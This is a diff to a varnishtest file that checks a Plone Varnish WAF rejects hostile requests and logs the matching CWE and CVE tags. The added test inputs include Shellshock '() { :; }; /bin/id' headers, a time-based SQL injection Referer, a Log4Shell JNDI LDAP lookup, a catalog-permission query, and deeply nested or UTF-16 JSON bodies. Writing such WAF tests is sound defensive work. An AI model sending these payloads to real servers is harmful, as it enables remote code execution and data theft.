@@ -17,13 +17,16 @@ varnish v1 -arg "-p vcc_feature=-err_unref" -vcl+backend {
 
     # body-size with a small body.
     sub vcl_init {
-        var.global_set("plone_body_limit", "100B");
+        var.global_set("plone_body_limit", "300B");
     }
 
     sub vcl_recv {
         # The dollar and brace of Log4Shell are a macro in varnishtest: %24 is the dollar.
         if (req.http.X-Test-UA) {
             set req.http.User-Agent = regsub(req.http.X-Test-UA, "^%24", "$");
+        }
+        if (req.http.X-Test-Referer) {
+            set req.http.Referer = regsub(req.http.X-Test-Referer, "^%24", "$");
         }
         call plone_detect_client_ip;
         call plone_block_junk;
@@ -63,6 +66,24 @@ logexpect l1 -v v1 -g request {
     expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
     expect * * ReqURL {^/ua6$}
     expect * = VCL_Log {^waf:ua-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-rce$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-78$}
+    expect 0 = VCL_Log {^waf-cve:CVE-2014-6271$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/r1$}
+    expect * = VCL_Log {^waf:referer-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-sqli$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-89$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-66$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/r2$}
+    expect * = VCL_Log {^waf:referer-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-rce$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-917$}
+    expect 0 = VCL_Log {^waf-cve:CVE-2021-44228$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/r3$}
+    expect * = VCL_Log {^waf:referer-attack$}
     expect 0 = VCL_Log {^waf-attack:attack-rce$}
     expect 0 = VCL_Log {^waf-cwe:CWE-78$}
     expect 0 = VCL_Log {^waf-cve:CVE-2014-6271$}
@@ -263,6 +284,25 @@ logexpect l1 -v v1 -g request {
     expect 0 = VCL_Log {^waf-attack:attack-protocol$}
     expect 0 = VCL_Log {^waf-cwe:CWE-177$}
     expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/\+\+api\+\+/j1$}
+    expect * = VCL_Log {^waf:body-catalog$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-639$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/\+\+api\+\+/j2$}
+    expect * = VCL_Log {^waf:body-encoded$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-177$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/\+\+api\+\+/j3$}
+    expect * = VCL_Log {^waf:body-depth$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-674$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-230$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/\+\+api\+\+/j4$}
+    expect * = VCL_Log {^waf:body-charset$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-172$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
 } -start
 
 client c1 {
@@ -282,6 +322,15 @@ client c1 {
     rxresp
     expect resp.status == 400
     txreq -url "/ua6" -hdr "User-Agent: () { :; }; /bin/id"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/r1" -hdr "Referer: http://x/a?q=1' or sleep(5)"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/r2" -hdr "X-Test-Referer: %24{jndi:ldap://x/a}"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/r3" -hdr "Referer: () { :; }; /bin/id"
     rxresp
     expect resp.status == 400
     txreq -url "proxy.example:443" -req CONNECT
@@ -380,7 +429,7 @@ client c1 {
     txreq -url "/b1" -req POST -hdr "Content-Type: application/x-www-form-urlencoded; charset=utf-7" -body "a=1"
     rxresp
     expect resp.status == 415
-    txreq -url "/b2" -req POST -hdr "Content-Type: application/x-www-form-urlencoded" -body "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    txreq -url "/b2" -req POST -hdr "Content-Type: application/x-www-form-urlencoded" -body "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
     rxresp
     expect resp.status == 413
     txreq -url "/b3" -req POST -hdr "Content-Type: application/x-www-form-urlencoded" -body "plone_utils/deleteObjectsByPaths:method=1"
@@ -395,6 +444,18 @@ client c1 {
     txreq -url "/b6" -req POST -hdr "Content-Type: application/x-www-form-urlencoded" -body "query.i:records=%61b"
     rxresp
     expect resp.status == 400
+    txreq -url "/++api++/j1" -req POST -hdr "Content-Type: application/json" -body "{\"query\":[{\"i\":\"allowedRolesAndUsers_range\"}]}"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/++api++/j2" -req POST -hdr "Content-Type: application/json" -body "{\"query\":[{\"i\":\"\\u0061b\"}]}"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/++api++/j3" -req POST -hdr "Content-Type: application/json" -body "[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]]"
+    rxresp
+    expect resp.status == 400
+    sendhex "50 4f 53 54 20 2f 2b 2b 61 70 69 2b 2b 2f 6a 34 20 48 54 54 50 2f 31 2e 31 0d 0a 48 6f 73 74 3a 20 78 0d 0a 43 6f 6e 74 65 6e 74 2d 54 79 70 65 3a 20 61 70 70 6c 69 63 61 74 69 6f 6e 2f 6a 73 6f 6e 0d 0a 43 6f 6e 74 65 6e 74 2d 4c 65 6e 67 74 68 3a 20 32 34 0d 0a 0d 0a 7b 00 22 00 71 00 75 00 65 00 72 00 79 00 22 00 3a 00 5b 00 5d 00 7d 00"
+    rxresp
+    expect resp.status == 415
 } -run
 
 logexpect l1 -wait
